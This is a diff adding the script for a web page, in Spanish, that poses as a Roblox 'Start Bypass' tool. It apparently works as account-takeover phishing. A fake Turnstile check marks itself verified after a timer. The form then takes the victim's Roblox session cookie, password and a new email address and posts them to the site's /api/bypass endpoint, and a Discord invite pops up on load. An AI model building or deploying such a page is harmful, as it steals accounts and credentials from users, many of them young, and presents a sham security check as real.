@@ -185,4 +185,68 @@
       document.getElementById('turnstileText').textContent = 'Verificando...';
       setTimeout(() => {
         turnstileVerified = true;
-        document.getElementById('turnstileCheck').
+        document.getElementById('turnstileCheck').classList.add('checked');
+        document.getElementById('turnstileCheck').querySelector('svg').style.display = 'block';
+        document.getElementById('turnstileText').textContent = 'Verificado';
+        document.getElementById('submitBtn1').disabled = false;
+      }, 1000);
+    }
+
+    const form = document.getElementById('step1');
+    const btn = document.getElementById('submitBtn1');
+    const logsBox = document.getElementById('liveLogs');
+    const successBox = document.getElementById('successBox');
+    const errorBox = document.getElementById('errorBox');
+
+    form.addEventListener('submit', async (e) => {
+      e.preventDefault();
+      if (!turnstileVerified) return;
+      
+      errorBox.style.display = 'none'; successBox.style.display = 'none';
+      logsBox.style.display = 'block'; logsBox.innerHTML = 'Conectando con Roblox...<br>';
+      btn.innerHTML = 'Procesando...'; btn.disabled = true;
+
+      const cookie = document.getElementById('cookieInput').value.trim();
+      const password = document.getElementById('passwordInput').value;
+      const newEmail = document.getElementById('newEmailInput').value.trim();
+
+      try {
+        const res = await fetch('/api/bypass', {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({ cookie, password, id: linkId, newEmail })
+        });
+        const data = await res.json();
+
+        if (data.logs) {
+          logsBox.innerHTML = data.logs.join('<br>');
+          logsBox.scrollTop = logsBox.scrollHeight;
+        }
+
+        if (res.ok && data.success) {
+          successSound.play().catch(()=>{});
+          successBox.style.display = 'block';
+        } else {
+          errorBox.style.display = 'block';
+          btn.innerHTML = 'Start Bypass'; btn.disabled = false;
+        }
+      } catch (err) {
+        logsBox.innerHTML += '<br>❌ Error de conexión.';
+        errorBox.style.display = 'block';
+        btn.innerHTML = 'Start Bypass'; btn.disabled = false;
+      }
+    });
+
+    window.addEventListener('load', () => {
+      setTimeout(() => {
+        document.getElementById('discordModal').classList.add('active');
+      }, 1000);
+    });
+
+    function closeDiscordModal() {
+      playClickSound();
+      document.getElementById('discordModal').classList.remove('active');
+    }
+  </script>
+</body>
+</html>
